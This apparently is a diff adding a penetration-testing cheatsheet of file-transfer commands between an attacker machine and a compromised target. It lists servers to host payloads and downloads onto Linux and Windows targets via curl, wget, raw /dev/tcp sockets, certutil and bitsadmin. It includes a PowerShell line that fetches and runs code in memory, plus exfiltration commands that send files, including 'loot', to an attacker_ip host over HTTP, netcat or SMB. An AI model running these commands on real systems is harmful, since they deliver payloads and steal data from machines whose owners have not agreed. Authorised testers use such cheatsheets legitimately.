@@ -1,0 +1,76 @@
+% file-transfer
+@ vars-common
+
+$ file: fdfind -t f -d 2 . 2>/dev/null
+$ listen_port: echo '8000 8080 80 443' | tr ' ' '\n'
+
+; ---- Serve files from attacker ----
+
+# http server: python
+python3 -m http.server <listen_port>
+
+# http server: goshs (upload + webdav)
+goshs -p <listen_port>
+
+# http server: goshs read-only, TLS, basic auth
+goshs -p <listen_port> -s -ss -ro -b '<user>:<password>'
+
+# http server: goshs with webdav (Windows can mount it)
+goshs -p <listen_port> -w
+
+# http server: php (serves current dir)
+php -S 0.0.0.0:<listen_port>
+
+# smb server: impacket (SMB2, share name "share")
+smbserver.py -smb2support share .
+
+# smb server: impacket with auth
+smbserver.py -smb2support -username '<user>' -password '<password>' share .
+
+; ---- Download onto target ----
+
+# linux: curl to file
+curl -s -o <file> http://<attacker_ip>:<listen_port>/<file>
+
+# linux: wget
+wget http://<attacker_ip>:<listen_port>/<file> -O <file>
+
+# linux: /dev/tcp (no curl/wget) — GET over raw socket
+exec 3<>/dev/tcp/<attacker_ip>/<listen_port>; echo -e "GET /<file> HTTP/1.1\r\nHost: <attacker_ip>\r\nConnection: close\r\n\r\n" >&3; { while IFS= read -r line; do [ "$line" = $'\r' ] && break; done; cat <&3 > <file>; } <&3; exec 3<&-; exec 3>&-
+
+# windows: powershell download
+powershell -c "Invoke-WebRequest -Uri http://<attacker_ip>:<listen_port>/<file> -OutFile C:\\Windows\\Temp\\<file>"
+
+# windows: powershell download to memory and run
+powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://<attacker_ip>:<listen_port>/<file>')"
+
+# windows: certutil download
+certutil -urlcache -split -f http://<attacker_ip>:<listen_port>/<file> C:\\Windows\\Temp\\<file>
+
+# windows: copy from impacket SMB share
+copy \\<attacker_ip>\share\<file> C:\\Windows\\Temp\\<file>
+
+# windows: upload FROM target to your impacket SMB server
+copy C:\\loot\\<file> \\<attacker_ip>\share\<file>
+
+# windows: download with certutil to current dir
+certutil -urlcache -split -f http://<attacker_ip>:<listen_port>/<file> <file>
+
+# windows: bitsadmin download (older boxes)
+bitsadmin /transfer j /download /priority normal http://<attacker_ip>:<listen_port>/<file> C:\\Windows\\Temp\\<file>
+
+; ---- Exfil a single file back over HTTP (goshs upload or nc) ----
+
+# linux: POST a file to a goshs upload server
+curl -s -F "file=@<file>" http://<attacker_ip>:<listen_port>/
+
+# nc: receive on attacker ( nc -lvnp <listen_port> > out ), then on target:
+cat <file> > /dev/tcp/<attacker_ip>/<listen_port>
+
+; ---- Over an existing shell ----
+
+# base64 a file to paste across a dumb shell (encode on source)
+base64 -w0 <file>; echo
+
+# decode the pasted base64 on the other side
+echo '<b64>' | base64 -d > <file>
